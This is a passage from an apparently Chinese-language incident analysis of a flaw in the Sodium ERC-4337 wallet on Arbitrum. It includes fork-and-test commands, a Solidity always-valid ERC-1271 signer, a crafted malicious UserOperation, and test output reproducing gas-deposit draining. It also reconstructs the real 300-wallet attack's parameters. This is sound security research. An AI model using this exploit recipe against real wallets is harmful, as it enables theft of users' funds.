+<figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 终端 A：fork 攻击前一块</span></span><br><span class="line"><span class="built_in">cd</span> poc</span><br><span class="line"><span class="built_in">export</span> ARBITRUM_RPC_URL=<span class="string">&#x27;https://你的-archive-rpc&#x27;</span></span><br><span class="line">anvil \</span><br><span class="line">  --fork-url <span class="string">&quot;<span class="variable">$ARBITRUM_RPC_URL</span>&quot;</span> \</span><br><span class="line">  --fork-block-number 483046804 \</span><br><span class="line">  --chain-id 31337 \</span><br><span class="line">  --host 127.0.0.1 \</span><br><span class="line">  --port 8545</span><br><span class="line"></span><br><span class="line"><span class="comment"># 终端 B：跑 PoC</span></span><br><span class="line"><span class="built_in">cd</span> poc</span><br><span class="line"><span class="built_in">export</span> FORK_URL=<span class="string">&#x27;http://127.0.0.1:8545&#x27;</span></span><br><span class="line">forge <span class="built_in">test</span> \</span><br><span class="line">  --fork-url <span class="string">&quot;<span class="variable">$FORK_URL</span>&quot;</span> \</span><br><span class="line">  --match-path <span class="built_in">test</span>/SodiumPrefundDrain.t.sol \</span><br><span class="line">  --match-test test_PoC_ForkedArbitrumPrefundSettlement \</span><br><span class="line">  -vvvv</span><br></pre></td></tr></table></figure>
+
+<p>预期区块号为 <code>483046804</code>；<code>31337</code> 是本地 fork 的链 ID。主测结果为 <code>[PASS] test_PoC_ForkedArbitrumPrefundSettlement</code>。攻击之后漏洞是否仍在，见第 6 章的最新快照 fork，不在本章范围内。</p>
+<h3 id="4-2-构造恶意-ERC-1271-signer"><a href="#4-2-构造恶意-ERC-1271-signer" class="headerlink" title="4.2 构造恶意 ERC-1271 signer"></a>4.2 构造恶意 ERC-1271 signer</h3><p>PoC 本地部署 <code>AlwaysValid1271</code>：对任意消息、任意签名字节恒返回 ERC-1271 magic value <code>0x1626ba7e</code>。它对应真实攻击中合约 B 的签名接口，但地址、代码和后续驱动逻辑都不是链上那份自毁合约。</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br></pre></td><td class="code"><pre><span class="line">contract AlwaysValid1271 is IERC1271 &#123;</span><br><span class="line">    bytes4 internal constant MAGICVALUE = 0x1626ba7e;</span><br><span class="line"></span><br><span class="line">    function isValidSignature(bytes32, bytes calldata)</span><br><span class="line">        external</span><br><span class="line">        pure</span><br><span class="line">        override</span><br><span class="line">        returns (bytes4)</span><br><span class="line">    &#123;</span><br><span class="line">        return MAGICVALUE;</span><br><span class="line">    &#125;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>对照合约 <code>Rejecting1271</code> 恒返回 <code>0xffffffff</code>，用于第 4.6 节证明：并不是“随便传一个合约地址都能过”，返回 <code>0</code> 才是副作用能够保留的必要条件。</p>
+<h3 id="4-3-构造恶意-UserOperation"><a href="#4-3-构造恶意-UserOperation" class="headerlink" title="4.3 构造恶意 UserOperation"></a>4.3 构造恶意 UserOperation</h3><p>PoC 直接调用 fork 上的真实 <code>EntryPoint.handleOps</code>，不经过 Bundler 或 SDK。<code>sender</code> 指向同一受害钱包，<code>signer == AddSession.sessionKey ==</code> 本地恶意合约，<code>_authProof</code> 传入单字节占位值 <code>hex&quot;00&quot;</code>（不构成任何有效 proof），<code>callGasLimit = 0</code>，<code>paymasterAndData</code> 为空。本地参数则刻意不同于链上样例：单价固定为 <code>1 gwei</code>，避免一次抽干 fork 余额。</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br></pre></td><td class="code"><pre><span class="line">UserOperation(&#123;</span><br><span class="line">    sender: victim,                 // 0x65DE72bD...20804</span><br><span class="line">    nonce: entryPoint.getNonce(victim, 0),  // 攻击前为 176</span><br><span class="line">    initCode: hex&quot;&quot;,</span><br><span class="line">    callData: abi.encodeWithSelector(</span><br><span class="line">        Sodium.executeWithSodiumAuthSession.selector,</span><br><span class="line">        AddSession(&#123;</span><br><span class="line">            sessionKey: address(evilSigner),</span><br><span class="line">            sessionUniqueId: 0x11223344,</span><br><span class="line">            sessionExpires: uint64(block.timestamp + 1 days)</span><br><span class="line">        &#125;),</span><br><span class="line">        hex&quot;00&quot;,                    // _authProof（占位单字节，非空，同样不是有效 proof）</span><br><span class="line">        new Transaction[](0)</span><br><span class="line">    ),</span><br><span class="line">    callGasLimit: 0,</span><br><span class="line">    verificationGasLimit: 300_000,</span><br><span class="line">    preVerificationGas: 100_000,</span><br><span class="line">    maxFeePerGas: 1 gwei,</span><br><span class="line">    maxPriorityFeePerGas: 1 gwei,</span><br><span class="line">    paymasterAndData: hex&quot;&quot;,</span><br><span class="line">    signature: abi.encodePacked(bytes1(0x01), address(evilSigner), bytes1(0x00))</span><br><span class="line">&#125;);</span><br><span class="line">// handleOps([op], payable(0xBEEF))</span><br></pre></td></tr></table></figure>
+
+<p>与 7 月 12 日攻击相比，这是同构复现，不是字节级复刻：</p>
+<table>
+<thead>
+<tr>
+<th>项</th>
+<th>7 月 12 日链上样例</th>
+<th>本地 PoC</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>受害钱包</td>
+<td><code>0x65de...0804</code></td>
+<td>同一地址</td>
+</tr>
+<tr>
+<td><code>nonce</code></td>
+<td><code>176</code></td>
+<td><code>getNonce(victim, 0)</code>，攻击前为 <code>176</code></td>
+</tr>
+<tr>
+<td>signer &#x2F; sessionKey</td>
+<td>自毁合约 B</td>
+<td>本地 <code>AlwaysValid1271</code></td>
+</tr>
+<tr>
+<td><code>maxFeePerGas</code></td>
+<td><code>4,061.50257806 gwei</code></td>
+<td><code>1 gwei</code>（故意压低）</td>
+</tr>
+<tr>
+<td><code>verificationGasLimit</code></td>
+<td><code>33,550</code></td>
+<td><code>300,000</code></td>
+</tr>
+<tr>
+<td>签名封装</td>
+<td>53 字节（尾部 <code>bytes32(0)</code>）</td>
+<td><code>0x01 || signer || 0x00</code></td>
+</tr>
+<tr>
+<td>目的</td>
+<td>按可抽取余额抽干</td>
+<td>用可控单价证明结算路径</td>
+</tr>
+</tbody></table>
+<h3 id="4-4-验证绕过与-EntryPoint-结算"><a href="#4-4-验证绕过与-EntryPoint-结算" class="headerlink" title="4.4 验证绕过与 EntryPoint 结算"></a>4.4 验证绕过与 EntryPoint 结算</h3><p>恶意操作进入 Sodium 后，流程与真实攻击相同：</p>
+<ol>
+<li><code>checkValidSodiumSignature</code> 从签名封装中读取攻击者填写的 <code>signer</code>。</li>
+<li><code>SignatureChecker</code> 调用该 signer 的 ERC-1271 接口，得到 <code>0x1626ba7e</code>。</li>
+<li><code>_validateSignature</code> 从 <code>callData</code> 中读取攻击者填写的 <code>sessionKey</code>；二者相同且默认 <code>isSafe == true</code>，于是返回 <code>validationData == 0</code>。</li>
+<li><code>_authProof</code> 尚未验证，EntryPoint 却已把该结果当作账户验证成功。</li>
+<li>验证阶段支付 prefund；执行阶段因 <code>callGasLimit = 0</code> 立即失败，伪造 session 不会被写入。</li>
+</ol>
+<p>在攻击前 fork 上，主测 <code>test_PoC_ForkedArbitrumPrefundSettlement</code> 的实测结果为：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">AlwaysValid1271::isValidSignature(...) → 0x1626ba7e</span><br><span class="line">Sodium.validateUserOp(...) → validationData == 0</span><br><span class="line">victim 补缴 prefund（fallback&#123;value: 3.953e14&#125; + Deposited）</span><br><span class="line">innerHandleOp → executeWithSodiumAuthSession → OutOfGas</span><br><span class="line">UserOperationEvent(..., success: false, actualGasCost: 1.401e14)</span><br><span class="line">_compensate(0xBEEF)：fallback&#123;value: 140122000000000&#125;</span><br><span class="line">getNonce: 176 → 177</span><br><span class="line">isSessionOwner(AlwaysValid1271) == false</span><br></pre></td></tr></table></figure>
+
+<table>
+<thead>
+<tr>
+<th>读数</th>
+<th>值 (wei)</th>
+<th>约合 ETH</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>victimDepositBefore</code></td>
+<td><code>4_635_700_000_000</code></td>
+<td><code>4.6357e-6</code></td>
+</tr>
+<tr>
+<td><code>requiredPrefund</code></td>
+<td><code>400_000_000_000_000</code></td>
+<td><code>0.4</code></td>
+</tr>
+<tr>
+<td><code>actualGasUsed</code></td>
+<td><code>140_122</code></td>
+<td>—</td>
+</tr>
+<tr>
+<td><code>actualGasCost</code>（付给 <code>0xBEEF</code>）</td>
+<td><code>140_122_000_000_000</code></td>
+<td><code>0.140122</code></td>
+</tr>
+<tr>
+<td><code>victimDepositAfter</code>（未用 prefund 退回 deposit）</td>
+<td><code>259_878_000_000_000</code></td>
+<td><code>0.259878</code></td>
+</tr>
+</tbody></table>
+<p>单价是本地选择的 <code>1 gwei</code>，因此绝对金额远小于 5.1 中该钱包被抽走的约 <code>0.539774 ETH</code>；需要固化的是同一条机制：验证已通过、执行已失败、资金仍已结算。总资产（原生 ETH + EntryPoint deposit）净减少等于 <code>actualGasCost</code>。</p>
+<h3 id="4-5-PoC-关键断言和运行结果"><a href="#4-5-PoC-关键断言和运行结果" class="headerlink" title="4.5 PoC 关键断言和运行结果"></a>4.5 PoC 关键断言和运行结果</h3><p>gas 路径测试把上述结果写成可执行断言：业务事件失败、伪造 session 未登记，但受害者总余额下降且 beneficiary 收到结算。</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br></pre></td><td class="code"><pre><span class="line">entryPoint.handleOps(ops, payable(BENEFICIARY));</span><br><span class="line"></span><br><span class="line">require(nonceAfter == nonceBefore + 1, &quot;nonce did not advance&quot;);</span><br><span class="line">require(_userOpSuccessFromLogs() == false, &quot;execution should fail&quot;);</span><br><span class="line">require(</span><br><span class="line">    victimEthAfter + victimDepositAfter &lt;</span><br><span class="line">        victimEthBefore + victimDepositBefore,</span><br><span class="line">    &quot;victim did not pay prefund&quot;</span><br><span class="line">);</span><br><span class="line">require(beneficiaryAfter &gt; beneficiaryBefore, &quot;no gas settlement&quot;);</span><br><span class="line">require(!sessionExists, &quot;session should not be added&quot;);</span><br></pre></td></tr></table></figure>
+
+<p>同一文件中还有定量对照：<code>test_QuantitativePrefundSettlementAccounting</code> 换用攻击同款单价 <code>4,061,502,578,060 wei</code>。本地 cold fork 用链上的 <code>verificationGasLimit = 33,550</code> 会触发 <code>AA40</code>，因此测试将其抬到 <code>80,000</code>，并 <code>vm.deal</code> 补足超出原余额的 prefund。该测试不要求合约 B 的地址，只验证事件成本、beneficiary 实收、受害钱包总损失三者逐 wei 相等，且 <code>actualGasUsed</code> 与链上 <code>132,900</code> 同量级。</p>
+<table>
+<thead>
+<tr>
+<th>测试</th>
+<th>含义</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>test_PoC_ForkedArbitrumPrefundSettlement</code></td>
+<td>攻击前真实余额上，<code>1 gwei</code> 复现「假签名过验证 → 执行失败 → gas 仍被结算」</td>
+</tr>
+<tr>
+<td><code>test_QuantitativePrefundSettlementAccounting</code></td>
+<td>攻击同款单价下，结算会计闭合</td>
+</tr>
+<tr>
+<td><code>test_Control_Rejecting1271_RevertsWithAA24</code></td>
+<td>拒绝签名 → <code>handleOps</code> 以 <code>AA24</code> 失败，beneficiary 与 nonce 不变</td>
+</tr>
+</tbody></table>
+<h3 id="4-6-对照测试：无效签名触发-AA24"><a href="#4-6-对照测试：无效签名触发-AA24" class="headerlink" title="4.6 对照测试：无效签名触发 AA24"></a>4.6 对照测试：无效签名触发 AA24</h3><p>相应的对照测试使用拒绝签名的 ERC-1271 合约。Sodium 此时返回 <code>1</code>，EntryPoint 触发 <code>AA24 signature error</code> 并回滚整笔交易；beneficiary 余额和 nonce 均不变化。</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">try entryPoint.handleOps(ops, payable(BENEFICIARY)) &#123;</span><br><span class="line">    revert(&quot;expected handleOps to revert&quot;);</span><br><span class="line">&#125; catch (bytes memory reason) &#123;</span><br><span class="line">    require(_bytesContainsAa24(reason), &quot;expected AA24 signature error&quot;);</span><br><span class="line">&#125;</span><br><span class="line">require(BENEFICIARY.balance == beneficiaryBefore);</span><br><span class="line">require(entryPoint.getNonce(victim, 0) == nonceBefore);</span><br></pre></td></tr></table></figure>
+
+<p>因此，第 3 章指出的错误返回值不是纸面问题：只有返回 <code>0</code>，验证阶段的 prefund 和 gas 结算才会保留。</p>
+<h2 id="5-真实攻击事件"><a href="#5-真实攻击事件" class="headerlink" title="5. 真实攻击事件"></a>5. 真实攻击事件</h2><h3 id="5-1-2026-07-12-gas-押金批量洗劫"><a href="#5-1-2026-07-12-gas-押金批量洗劫" class="headerlink" title="5.1 2026-07-12 gas 押金批量洗劫"></a>5.1 2026-07-12 gas 押金批量洗劫</h3><p>主攻击交易<br><a target="_blank" rel="noopener" href="https://arbiscan.io/tx/0x738995176c3bbd22f8deabd7a1e6b89a044231781b39aa2f350897535e6d7bc1"><code>0x738995...6d7bc1</code></a><br>由 EOA <code>0x7bD736631Afbe1d3795a94F60574f7fA0aE89347</code> 发起。攻击者创建合约 A，A 在同一交易内创建并调用合约 B，B 对每个目标单独调用公开的 <code>EntryPoint.handleOps</code>。全部 300 条 <code>UserOperationEvent</code> 均为 <code>success = false</code>，但 <code>actualGasCost</code> 总和为 <strong>11.761122296529424 ETH</strong>。</p>
+<p><img src="/lab/sodium-erc4337/picture/5.1.png" alt="gas 押金批量洗劫"></p>
+<h4 id="5-1-1-攻击前提"><a href="#5-1-1-攻击前提" class="headerlink" title="5.1.1 攻击前提"></a>5.1.1 攻击前提</h4><p>在 3.5 给出的一般可利用条件基础上，构造这次 gas 押金洗劫还需要：</p>
+<ul>
+<li>目标是 Sodium 钱包用户；</li>
+<li>目标钱包 nonce 可被正确填写；</li>
+<li>默认安全状态或外部 validator 的结果能使 <code>isSafe</code> 通过；</li>
+<li>攻击者能部署恒返回 ERC-1271 magic value 的合约；</li>
+<li>钱包持有原生 ETH 或 EntryPoint deposit。</li>
+</ul>
+<h4 id="5-1-2-攻击合约-A-B"><a href="#5-1-2-攻击合约-A-B" class="headerlink" title="5.1.2 攻击合约 A &#x2F; B"></a>5.1.2 攻击合约 A &#x2F; B</h4><p>攻击者用一笔“合约创建”交易启动两级自毁合约链：</p>
+<ul>
+<li><strong>合约 A</strong>（启动器，<a target="_blank" rel="noopener" href="https://arbiscan.io/address/0xDdF10e090791369024Cfa51C3dF1192bfeda3EAe"><code>0xDdF10e090791369024Cfa51C3dF1192bfeda3EAe</code></a>）：<code>CREATE</code> 合约 B、触发它，然后自毁。</li>
+<li><strong>合约 B</strong>（<code>0xfC99FA4b30bDB2E3da90706882A24759307b0343</code>）：实现恒返回 magic value 的 <code>isValidSignature</code>，并在 <code>fallback()</code> 中循环硬编码的目标钱包，逐个构造未经钱包授权的恶意 <code>UserOperation</code>，每个目标单独调用一次 <code>handleOps([userOp], beneficiary=B)</code>。</li>
+</ul>
+<p>两份合约均在交易结束时 <code>SELFDESTRUCT</code>。根据 EIP-6780，交易内创建又自毁的合约会被完全清空代码，因此链上查不到“已验证源码”；分析依赖交易永久保留的原始创建字节码，并通过 <code>pyevmasm</code> 反汇编还原。B 对每个目标<strong>单独</strong>调用一次 <code>handleOps([userOp], beneficiary=B)</code>，而不是把 300 个 UserOperation 一次性放进同一个 <code>ops</code> 数组。</p>
+<h4 id="5-1-3-真实-UserOperation-构造"><a href="#5-1-3-真实-UserOperation-构造" class="headerlink" title="5.1.3 真实 UserOperation 构造"></a>5.1.3 真实 UserOperation 构造</h4><p>下表是 B 针对第一个受害钱包 <code>0x65de72bd1897b017c91f41c86de2b15873320804</code> 构造的一条真实<br>UserOperation。<code>nonce</code> 和结算结果来自该笔交易的 <code>UserOperationEvent</code>；固定结构、<code>callData</code> 和 gas<br>限额来自本地保存的 B 运行时代码。<code>maxFeePerGas</code> 是该受害者这一条操作的实际价格，不能误写成全部 300 条操作的统一常数。</p>
+<table>
+<thead>
+<tr>
+<th>字段</th>
+<th>该 UserOperation 的实际值</th>
+</tr>
+</thead>
+<tbody><tr>
+<td><code>sender</code></td>
+<td><code>0x65de72bd1897b017c91f41c86de2b15873320804</code>（受害 Sodium Proxy）</td>
+</tr>
+<tr>
+<td><code>nonce</code></td>
+<td><code>176</code></td>
+</tr>
+<tr>
+<td><code>initCode</code></td>
+<td><code>0x</code>（账户已部署）</td>
+</tr>
+<tr>
+<td><code>callData</code></td>
+<td><code>executeWithSodiumAuthSession</code>，selector <code>0x28f8aa4d</code>；<code>AddSession.sessionKey = 0xfC99FA4b30bDB2E3da90706882A24759307b0343</code>；<code>sessionUniqueId = 0x11111111</code>；<code>sessionExpires = 1783939084</code>（区块时间戳 <code>1783852684 + 86400</code>）；<code>_authProof = 0x</code>；<code>Transaction[] = []</code></td>
+</tr>
+<tr>
+<td><code>callGasLimit</code></td>
+<td><code>0</code></td>
+</tr>
+<tr>
+<td><code>verificationGasLimit</code></td>
+<td><code>33,550</code></td>
+</tr>
+<tr>
+<td><code>preVerificationGas</code></td>
+<td><code>100,000</code></td>
+</tr>
+<tr>
+<td><code>maxFeePerGas</code></td>
+<td><code>4,061,502,578,060 wei</code>（<code>4,061.50257806 gwei</code>）</td>
+</tr>
+<tr>
+<td><code>maxPriorityFeePerGas</code></td>
+<td><code>4,061,502,578,060 wei</code>（与 <code>maxFeePerGas</code> 相等）</td>
+</tr>
+<tr>
+<td><code>paymasterAndData</code></td>
+<td><code>0x</code></td>
+</tr>
+<tr>
+<td><code>signature</code></td>
+<td>&#96;0x01</td>
+</tr>
+<tr>
+<td><code>beneficiary</code>（<code>handleOps</code> 参数，不属于 UserOperation）</td>
+<td><code>0xfC99FA4b30bDB2E3da90706882A24759307b0343</code></td>
+</tr>
+</tbody></table>
+<p>对应结构可写成：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br></pre></td><td class="code"><pre><span class="line">UserOperation(&#123;</span><br><span class="line">    sender: 0x65de72bd1897b017c91f41c86de2b15873320804,</span><br><span class="line">    nonce: 176,</span><br><span class="line">    initCode: hex&quot;&quot;,</span><br><span class="line">    callData: hex&quot;28f8aa4d&quot; /* executeWithSodiumAuthSession(</span><br><span class="line">        AddSession(&#123;</span><br><span class="line">            sessionKey: 0xfC99FA4b30bDB2E3da90706882A24759307b0343,</span><br><span class="line">            sessionUniqueId: 0x11111111,</span><br><span class="line">            sessionExpires: 1783939084</span><br><span class="line">        &#125;),</span><br><span class="line">        hex&quot;&quot;,          // _authProof</span><br><span class="line">        new Transaction[](0)</span><br><span class="line">    ) */,</span><br><span class="line">    callGasLimit: 0,</span><br><span class="line">    verificationGasLimit: 33550,</span><br><span class="line">    preVerificationGas: 100000,</span><br><span class="line">    maxFeePerGas: 4061502578060,</span><br><span class="line">    maxPriorityFeePerGas: 4061502578060,</span><br><span class="line">    paymasterAndData: hex&quot;&quot;,</span><br><span class="line">    signature: abi.encodePacked(</span><br><span class="line">        bytes1(0x01),</span><br><span class="line">        address(0xfC99FA4b30bDB2E3da90706882A24759307b0343),</span><br><span class="line">        bytes32(0)</span><br><span class="line">    )</span><br><span class="line">&#125;);</span><br><span class="line">// handleOps([op], payable(0xfC99FA4b30bDB2E3da90706882A24759307b0343))</span><br></pre></td></tr></table></figure>
+
+<p>攻击者让 <code>sender</code> 指向受害钱包，同时使 <code>signer == AddSession.sessionKey == B</code>。B 的<br><code>isValidSignature</code> 对任意输入恒返回 ERC-1271 magic value <code>0x1626ba7e</code>；但 B 只是本次<br>UserOperation 的 signer，并非受害钱包已经授权的 session key。</p>
+<p>该操作的链上结果为 <code>success = false</code>、<code>actualGasUsed = 132,900</code>、<br><code>actualGasCost = 539,773,692,624,174,000 wei</code>（约 <code>0.539774 ETH</code>）。二者满足：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">132,900 × 4,061,502,578,060</span><br><span class="line">= 539,773,692,624,174,000 wei</span><br></pre></td></tr></table></figure>
+
+<p><code>maxFeePerGas</code> 不是全部 300 条操作共用的常数。B 会按该钱包可抽取的 ETH &#x2F; deposit 计算单价；本条是第一个目标的实际取值。限额字段则是写死的：<code>callGasLimit = 0</code>、<code>verificationGasLimit = 33,550</code>、<code>preVerificationGas = 100,000</code>。</p>
+<h4 id="5-1-4-签名与验证绕过"><a href="#5-1-4-签名与验证绕过" class="headerlink" title="5.1.4 签名与验证绕过"></a>5.1.4 签名与验证绕过</h4><p>恶意操作进入 Sodium 后，流程是：</p>
+<ol>
+<li><code>checkValidSodiumSignature</code> 从签名封装中读取攻击者填写的 <code>signer</code>。</li>
+<li><code>SignatureChecker</code> 调用该 signer 的 ERC-1271 接口。</li>
+<li>恶意合约恒返回 <code>0x1626ba7e</code>，使 <code>valid == true</code>。</li>
+<li><code>_validateSignature</code> 从 <code>callData</code> 中读取攻击者填写的 <code>sessionKey</code>。</li>
+<li>两个地址相同且默认 <code>isSafe == true</code>，所以 <code>_validateSignature</code> 返回 <code>validationData == 0</code>（账户验证成功）。</li>
+<li><code>_authProof</code> 尚未验证，EntryPoint 却已得到 <code>validationData == 0</code> 所表示的账户验证成功结果。</li>
+</ol>
+<p>ERC-4337 v0.6 中的回滚阀门如下：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line">function _validateAccountAndPaymasterValidationData(...) internal view &#123;</span><br><span class="line">    (address aggregator, bool outOfTimeRange) = _getValidationData(validationData);</span><br><span class="line">    if (expectedAggregator != aggregator) &#123;</span><br><span class="line">        revert FailedOp(opIndex, &quot;AA24 signature error&quot;);</span><br><span class="line">    &#125;</span><br><span class="line">    ...</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure>
+
+<p>若 Sodium 返回 <code>1</code>，EntryPoint 会触发 <code>AA24</code> 并回滚整笔交易，包括此前验证调用中的状态变化。但漏洞让 Sodium 返回 <code>0</code>，因此该回滚阀门不会触发。第 4.6 节用拒绝签名的对照测试独立验证这一点。</p>
+<h4 id="5-1-5-EntryPoint-prefund-与-gas-结算"><a href="#5-1-5-EntryPoint-prefund-与-gas-结算" class="headerlink" title="5.1.5 EntryPoint prefund 与 gas 结算"></a>5.1.5 EntryPoint prefund 与 gas 结算</h4><p>EntryPoint 把恶意操作当作账户验证成功（<code>validationData == 0</code>）的正常操作，继续计算和收取 prefund，再进入执行阶段。其结算关系可简化为：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br></pre></td><td class="code"><pre><span class="line">requiredPrefund =</span><br><span class="line">    (callGasLimit + verificationGasLimit + preVerificationGas)</span><br><span class="line">    * maxFeePerGas</span><br><span class="line"></span><br><span class="line">missingAccountFunds = requiredPrefund - 账户已有 deposit 余额</span><br><span class="line">// 验证阶段：钱包向 EntryPoint 补足 missingAccountFunds</span><br><span class="line"></span><br><span class="line">actualGasCost =</span><br><span class="line">    (验证阶段实测 gas + preVerificationGas 声明值 + 执行阶段实测 gas)</span><br><span class="line">    * gasPrice</span><br><span class="line"></span><br><span class="line">refund = requiredPrefund - actualGasCost</span><br><span class="line">beneficiary 收到 = actualGasCost</span><br></pre></td></tr></table></figure>
+
+<p>代入上表第一条真实 UserOperation：</p>
+<figure class="highlight text"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br></pre></td><td class="code"><pre><span class="line">requiredPrefund</span><br><span class="line">    = (0 + 33,550 + 100,000) × 4,061,502,578,060</span><br><span class="line">    = 542,413,669,299,913,000 wei ≈ 0.542414 ETH</span><br><span class="line"></span><br><span class="line">actualGasCost</span><br><span class="line">    = 132,900 × 4,061,502,578,060</span><br><span class="line">    = 539,773,692,624,174,000 wei ≈ 0.539774 ETH</span><br><span class="line"></span><br><span class="line">refund ≈ 0.002640 ETH   // 记回受害钱包在 EntryPoint 中的 deposit</span><br><span class="line">beneficiary（合约 B）收到 = 0.539774 ETH</span><br></pre></td></tr></table></figure>
+
+<p>攻击者能够利用三个由发起方声明的字段：</p>
+<ul>
+<li>当 <code>maxFeePerGas == maxPriorityFeePerGas</code> 时，系统按旧式固定定价处理，不受真实 base fee 封顶，可将单价提高到远超网络市场价；</li>
+<li><code>preVerificationGas</code> 无法完全通过 <code>gasleft()</code> 实测，只能依赖调用方估算；</li>
+<li><code>callGasLimit</code> 可设为 <code>0</code>，使业务执行立即 out-of-gas，但不否定此前的账户验证成功结果和费用结算。</li>
+</ul>
+<p>正常 Arbitrum gas price 约为 0.01～0.1 gwei；若按约 0.05 gwei 计算，同样 <code>132,900</code> gas 仅值约 <code>0.0000066 ETH</code>。本条攻击单价被放大约 8 万倍。</p>
+<h4 id="5-1-6-业务执行失败但资产仍流出"><a href="#5-1-6-业务执行失败但资产仍流出" class="headerlink" title="5.1.6 业务执行失败但资产仍流出"></a>5.1.6 业务执行失败但资产仍流出</h4><p>“最终执行”必须区分两个阶段：</p>
+<p><strong>账户验证阶段已真实发生的行为：</strong></p>
+<ul>
+<li><code>_payPrefund(missingAccountFunds)</code> 向 EntryPoint 补足押金；</li>
+<li>nonce 校验及相关验证状态处理；</li>
+<li>EntryPoint 依据 <code>validationData == 0</code> 所表示的账户验证成功结果，向 <code>beneficiary</code>（合约 B）结算实际 gas 成本。</li>
+<li>7 月 12 日主交易的 <code>paymasterAndData</code> 为空，因此 <code>_approvePaymasterToken</code> 直接返回，没有产生代币授权。该函数是次日 Lumi Finance 事件的资产出口，见 5.2。</li>
+</ul>
+<p><strong>业务执行阶段尝试发生的行为：</strong></p>
+<ul>
+<li>EntryPoint 尝试按 <code>callData</code> 调用 <code>executeWithSodiumAuthSession</code>；</li>
+<li>只有进入该函数体后，代码才会运行 <code>validateAddSessionProof</code> 并校验 <code>_authProof</code>；</li>
+<li>当 <code>callGasLimit = 0</code> 时，该调用立即失败，session key 并未真正登记。</li>
+</ul>
+<p>因此，“执行失败”不等于“什么都没发生”。它只表示业务执行阶段失败；验证阶段已经发生的 prefund 和 gas 结算仍然真实存在。若账户验证最终被 EntryPoint 判为无效并触发整笔交易回滚，这些副作用才会一并撤销；本案正是通过返回 <code>0</code> 避开了该回滚。</p>
+<h4 id="5-1-7-完整链上攻击链"><a href="#5-1-7-完整链上攻击链" class="headerlink" title="5.1.7 完整链上攻击链"></a>5.1.7 完整链上攻击链</h4><p>主交易中的完整攻击链如下：</p>
+<ol>
+<li>攻击者 EOA 创建合约 A；A 创建合约 B。B 同时充当恒返回有效值的 ERC-1271 signer 和攻击驱动器。</li>
+<li>B 为每个目标 Sodium 钱包读取并填写正确 nonce。</li>
+<li>B 构造 <code>executeWithSodiumAuthSession</code> 调用，使 <code>sessionKey == signer == B</code>，并附上空 <code>_authProof</code>。</li>
+<li>B 对每个目标按可抽取余额选择 gas 价格；本例同时填入高 <code>maxFeePerGas</code> 与等值 <code>maxPriorityFeePerGas</code>，<code>callGasLimit = 0</code>，且不使用 Paymaster。</li>
